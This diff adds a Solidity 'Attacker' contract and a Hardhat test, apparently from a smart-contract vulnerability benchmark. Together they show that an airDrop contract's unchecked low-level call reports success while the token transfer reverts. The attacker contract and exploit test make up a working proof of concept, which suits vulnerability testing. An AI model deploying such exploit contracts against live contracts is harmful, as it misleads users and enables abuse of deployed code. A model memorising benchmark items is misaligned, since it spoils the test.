@@ -1,0 +1,119 @@
+```solidity
+pragma solidity ^0.4.24;
+
+import "../dataset/unchecked_low_level_calls/0xe894d54dca59cb53fe9cbc5155093605c7068220.sol";
+
+// A well-behaved ERC20-like token used for the honest functional check.
+contract GoodToken {
+    mapping(address => uint256) public balanceOf;
+    mapping(address => mapping(address => uint256)) public allowance;
+
+    constructor() public {
+        balanceOf[msg.sender] = 1000000;
+    }
+
+    function approve(address spender, uint256 v) public returns (bool) {
+        allowance[msg.sender][spender] = v;
+        return true;
+    }
+
+    function transferFrom(address from, address to, uint256 v) public returns (bool) {
+        require(balanceOf[from] >= v);
+        require(allowance[from][msg.sender] >= v);
+        balanceOf[from] -= v;
+        balanceOf[to] += v;
+        allowance[from][msg.sender] -= v;
+        return true;
+    }
+}
+
+// Malicious "token" whose transferFrom always reverts. Because airDrop does not
+// check the return value of the low-level call, the airDrop reports success
+// (returns true) even though no transfer ever happened. A correct fix that
+// checks the call result would revert instead.
+contract Attacker {
+    bool public hit;
+
+    // ERC20 transferFrom hook that always fails.
+    function transferFrom(address, address, uint256) public returns (bool) {
+        hit = true;
+        revert();
+    }
+
+    function attack(address _airdrop) public returns (bool) {
+        address[] memory tos = new address[](1);
+        tos[0] = address(this);
+        // caddress == this (the failing token). On the vulnerable contract this
+        // returns true despite the inner call failing; a fixed contract reverts.
+        return airDrop(_airdrop).transfer(address(this), address(this), tos, 1, 0);
+    }
+}
+```
+
+```javascript
+const fs = require("fs");
+const path = require("path");
+const { expect } = require("chai");
+const { ethers, network } = require("hardhat");
+
+const ARTIFACT = path.join(
+  __dirname,
+  "../../artifacts/contracts/dataset/unchecked_low_level_calls/0xe894d54dca59cb53fe9cbc5155093605c7068220.sol/airDrop.json"
+);
+
+const ATTACK_FILE = "contracts/llm/0xe894d54dca59cb53fe9cbc5155093605c7068220_attack.sol";
+
+describe("airDrop unchecked_low_level_calls", function () {
+  async function deployAirDrop() {
+    const json = JSON.parse(fs.readFileSync(ARTIFACT));
+    const F = await ethers.getContractFactory(json.abi, json.bytecode);
+    const c = await F.deploy();
+    await c.waitForDeployment();
+    return c;
+  }
+
+  it("functional check", async function () {
+    const [deployer, user, recipient] = await ethers.getSigners();
+
+    const airDrop = await deployAirDrop();
+    const airDropAddr = await airDrop.getAddress();
+
+    // Deploy a working token owned by the honest user.
+    const Token = await ethers.getContractFactory(ATTACK_FILE + ":GoodToken", user);
+    const token = await Token.deploy();
+    await token.waitForDeployment();
+    const tokenAddr = await token.getAddress();
+
+    // User authorizes the airDrop contract to move 100 tokens.
+    await (await token.connect(user).approve(airDropAddr, 100)).wait();
+
+    const before = await token.balanceOf(recipient.address);
+
+    const tx = await airDrop.transfer(user.address, tokenAddr, [recipient.address], 100, 0);
+    await tx.wait();
+
+    const after = await token.balanceOf(recipient.address);
+    expect(after - before).to.equal(100n);
+  });
+
+  it("exploit", async function () {
+    const airDrop = await deployAirDrop();
+    const airDropAddr = await airDrop.getAddress();
+
+    const Attacker = await ethers.getContractFactory(ATTACK_FILE + ":Attacker");
+    const attacker = await Attacker.deploy();
+    await attacker.waitForDeployment();
+
+    // On the vulnerable contract the inner transferFrom reverts, but because the
+    // return value of the low-level call is ignored, transfer() still returns
+    // true and does NOT revert -> silent failure reported as success.
+    const ret = await attacker.attack.staticCall(airDropAddr);
+    expect(ret).to.equal(true);
+
+    // The call itself must not revert on the vulnerable contract. A fixed
+    // contract (that checks the call result) would revert here, failing the test.
+    const tx = await attacker.attack(airDropAddr);
+    await tx.wait();
+  });
+});
+```
